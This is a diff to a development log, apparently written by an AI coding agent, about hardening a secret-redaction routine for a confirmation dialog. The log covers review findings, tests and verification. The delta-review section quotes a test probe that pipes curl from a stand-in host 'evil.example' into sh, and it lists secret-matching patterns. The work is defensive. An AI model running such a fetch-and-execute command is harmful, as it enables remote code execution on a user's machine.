@@ -2,7 +2,7 @@
 
 Branch `app/s8-fixes` from `app/s8-layout` (fa79506). Nothing pushed. Fixes for the independent review of stages 7 and 8 (NEEDS_FIXES, score 72).
 
-**State: done.** Code commit 69b9c47.
+**State: done.** Code commit 69b9c47, docs 06cdd02, redaction delta-review fixes c482e78.
 
 ## Web guidance
 
@@ -32,7 +32,7 @@ Frontend files (`src/renderer`, `src/preload`, `src/shared/auth.ts`) were writte
 - Logs name the key, the file, whether the dialog opened and the answer. They never contain the dialog text.
 - `smoke.ts` used to confirm plugin dirs directly. It now only logs `smoke.plugin_dirs_pending`, so the smoke path has no way to pin without the owner.
 
-**2. LOW: the raw helper command was shown.**
+**2. LOW: the raw helper command was shown.** (The rules below were replaced in the delta-review fixes; see that section.)
 The dialog runs `redactSecrets` on the value:
 - `sk-ant-…` becomes `sk-ant-[hidden]`;
 - `Bearer <token>` becomes `Bearer [hidden]`;
@@ -109,6 +109,37 @@ The first commit was blocked by the keel hook:
 `[F-secrets] git-guard: blocked - [F-secrets] Staged lines match a secret or private-address pattern: tests/controller.test.ts:193 (generic:api-key-sk), tests/owner-confirm.test.ts:19 (generic:api-key-sk), tests/owner-confirm.test.ts:28 (generic:api-key-sk). Unstage or redact them.`
 
 The lines were fake `sk-ant-` keys used to test the redaction. I stopped and reported. The coordinator then directed the hook's own remedy: the fixtures are built at runtime by `fakeAnthropicKey` in `tests/helpers/fakeSecrets.ts`, and no literal matching the pattern remains in `tests` or `src`. No assertion changed. The commit then passed.
+
+## Delta review fixes (06cdd02 reviewed NEEDS_FIXES 84)
+
+All three findings were in `src/main/ownerConfirm.ts`. Each got a red test first; 6 tests failed before the fix (`# tests 18, # pass 12, # fail 6`).
+
+1. **MED: a `Bearer` word could hide shell syntax.**
+   - Every rule now matches only the token charset `[A-Za-z0-9._~+/=-]` (RFC 6750 plus `=`), so `$ ( ) | ; & ` + "`" + ` < >`, spaces and quotes are never hidden.
+   - The probe `helper --token Bearer $(curl${IFS}-s${IFS}evil.example/p|sh)` displays unchanged.
+   - A property test checks, over six inputs, that every shell metacharacter keeps its count once the `[hidden N chars]` markers are removed.
+2. **LOW: the long base64 rule hid relative paths.**
+   - A run containing `/` is never hidden. Neither is one containing `.`; I added that so hostnames such as `Ev1l-C2Server-attacker-domain.example.com` stay visible.
+   - A hidden run of 16 or more characters shows its first 4 and last 4 around `…[hidden N chars]…`. Shorter runs show `[hidden N chars]`.
+   - Trade-off: a base64 secret that contains `/` or `.` stays visible.
+3. **LOW: some key shapes were missed.**
+   - `sk-ant-`, `glpat-`, `xox[abposr]-` and `api_key_`/`apikey_` prefixes now match case-insensitively, whatever the body's case. The prefix stays visible.
+   - A URL `user:password@` hides only the password.
+   - One test case for each.
+
+Fixtures: still built at runtime in `tests/helpers/fakeSecrets.ts` (`fakeAnthropicKey`, `fakeKey`, `urlWithPassword`). No literal key-shaped string remains; the only matches in `tests` are masked expectations (a prefix plus 4 characters).
+
+Mutation checks, each applied, run, then restored (`cmp` equal):
+- `Bearer` back to `[^\s"']+`: 1 fail;
+- runs with `/` hidden again: 1 fail;
+- prefixes case-sensitive: 1 fail.
+
+Verification after these fixes:
+- `keel test -- node --test 'tests/**/*.test.ts'`: 345 tests, 344 pass, 1 skipped, 0 fail.
+  - `KEEL-TEST {"run_id":"tr-20261207T172645Z-907a58","count":344,"exit":0,"evidence_id":"tests-20261207T172649Z-5060e66b","submodule_evidence":{}}`
+- `npx tsc --noEmit`: exit 0.
+- `npm run package`: rebuilt. Fuses read back the same as below. `codesign --verify --deep --strict`: exit 0.
+- Not relaunched: the change is in the dialog text only, and the dialog does not open at startup.
 
 ## Verification
 
